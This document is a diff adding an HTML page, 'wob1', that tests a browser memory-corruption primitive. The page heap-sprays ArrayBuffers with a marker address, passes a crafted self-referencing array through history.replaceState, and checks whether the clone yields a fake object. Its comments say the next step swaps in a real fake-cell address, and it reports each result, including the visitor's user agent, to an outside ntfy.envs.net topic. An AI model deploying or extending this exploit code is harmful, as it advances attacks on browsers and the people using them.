@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>wob1</title>
+<style>
+  html,body{margin:0;background:#000;color:#c0ffc0;font:13px/1.45 monospace;padding:8px}
+  #big{font:17px/1.4 monospace;font-weight:700;white-space:pre-wrap;word-break:break-all}
+  #log{color:#9a85b8;font-size:10px;white-space:pre-wrap;margin-top:8px}
+</style>
+</head>
+<body>
+<div id="big">wob1 starting…</div>
+<div id="log"></div>
+<script>
+// Exact shape from ufm42/wobkot src/userland.js fakeobj():
+//   crafted[2] = crafted          (self reference, not a shared object)
+//   crafted[0] = spray            (0xfffd entries; BigInt, two 4 MiB buffers, {}…)
+//   crafted[length-6] = -64000    (control)
+//   success is history.state.length === 0x50001
+// The two ArrayBuffers are pre-filled with the address to be read as a JSValue,
+// so slot 2 of the clone becomes an object at that address. Here the buffers
+// carry a marker first: if slot 2 comes back as an object, the mechanism works
+// and the next step is a real fake-cell address instead of a marker.
+(function () {
+  "use strict";
+  var big = document.getElementById("big");
+  var logEl = document.getElementById("log");
+  var TOPIC = "rmiharg-949beb0e10cc4fa0b3";
+  var seq = 0;
+  function send(line) {
+    seq++;
+    var t = "WOB1 " + seq + " " + line;
+    try { var img = new Image(); img.src = "https://ntfy.envs.net/" + TOPIC + "/publish?message=" + encodeURIComponent(t); } catch (e) {}
+    try { console.log("[WOB1] " + t); } catch (e) {}
+    logEl.textContent += t + "\n";
+  }
+  function show(t) { big.textContent = t; }
+
+  var LO = 0x41414141, HI = 0x41414141;    // marker address, never dereferenced
+
+  send("START ua=" + navigator.userAgent.slice(0, 70));
+  show("wob1 building the wobkot graph…");
+
+  var crafted, spray, spray1_u32, spray2_u32;
+  try {
+    crafted = new Array(0x10000);
+    spray = new Array(crafted.length - 3);
+
+    var i = 0;
+    spray[i++] = BigInt(1);
+    spray[i++] = new ArrayBuffer(0x400000);
+    spray[i++] = new ArrayBuffer(0x400000);
+    for (; i < spray.length; i++) spray[i] = {};
+
+    crafted[0] = spray;
+    crafted[1] = {};
+    crafted[2] = crafted;
+    crafted[crafted.length - 6] = -64000;
+
+    spray1_u32 = new Uint32Array(spray[1]);
+    spray2_u32 = new Uint32Array(spray[2]);
+    for (var j = 0; j < spray1_u32.length; j += 2) {
+      spray1_u32[j] = LO;
+      spray1_u32[j + 1] = HI;
+    }
+    spray2_u32.set(spray1_u32);
+  } catch (e) {
+    send("BUILD threw=" + e.name + ":" + e.message);
+    show("build threw: " + e.name);
+    return;
+  }
+  send("BUILD ok sprayLen=" + spray.length + " craftedLen=" + crafted.length);
+  show("wob1 replaceState…");
+
+  var st = null;
+  try {
+    history.replaceState(crafted, "");
+    st = history.state;
+  } catch (e) {
+    send("STATE threw=" + e.name + ":" + String(e.message).slice(0, 60));
+    show("replaceState threw: " + e.name);
+    return;
+  }
+
+  var len = -1, isArr = false, dupSelf = false, slotType = "?", slotIsSelf = false;
+  try { len = st.length; } catch (e) {}
+  try { isArr = Array.isArray(st); } catch (e) {}
+  try { dupSelf = st[2] === st; } catch (e) {}
+  try { slotType = (st[2] === null ? "null" : typeof st[2]); } catch (e) { slotType = "throw"; }
+  try { slotIsSelf = st[2] === st; } catch (e) {}
+
+  send("STATE len=0x" + (len >>> 0).toString(16) + " isArr=" + isArr +
+    " slot2=" + slotType + " slot2IsRoot=" + slotIsSelf);
+
+  var verdict = "unknown";
+  if (len === 0x50001 && slotType === "object") verdict = "MECHANISM-WORKS";
+  else if (len === 0x50001) verdict = "length-only";
+  else verdict = "length=" + len;
+
+  show("wob1\nlen=0x" + (len >>> 0).toString(16) + "\nslot2=" + slotType + "\n" + verdict);
+  send("VERDICT " + verdict);
+  send("DONE");
+})();
+</script>
+</body>
+</html>
